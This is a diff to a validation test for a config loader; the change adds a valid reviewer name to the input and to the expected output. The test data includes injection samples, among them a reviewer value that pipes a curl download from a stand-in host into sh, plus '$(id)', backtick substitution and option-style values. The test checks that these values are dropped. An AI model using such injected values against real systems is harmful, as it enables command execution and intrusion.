@@ -261,7 +261,7 @@ describe("loadConfig drops values that would become command arguments unless the
 
   it("keeps valid reviewers, scopes, types and labels and drops hostile ones", () => {
     const config = load({
-      prReviewers: ["octocat", "my-org/core-team", "x;curl${IFS}evil.example|sh", "--admin", 42],
+      prReviewers: ["octocat", "jane_acme", "my-org/core-team", "x;curl${IFS}evil.example|sh", "--admin", 42],
       scopes: [{ value: "auth", description: "ok" }, { value: "$(id)", description: "bad" }],
       branchTypes: ["feat", "-x", "a b"],
       commitTypes: [{ value: "fix", label: "fix" }, { value: "`id`", label: "bad" }],
@@ -272,7 +272,7 @@ describe("loadConfig drops values that would become command arguments unless the
       ],
     });
 
-    expect(config.prReviewers).toEqual(["octocat", "my-org/core-team"]);
+    expect(config.prReviewers).toEqual(["octocat", "jane_acme", "my-org/core-team"]);
     expect(config.scopes.map((s) => s.value)).toEqual(["auth"]);
     expect(config.branchTypes).toEqual(["feat"]);
     expect(config.commitTypes.map((t) => t.value)).toEqual(["fix"]);
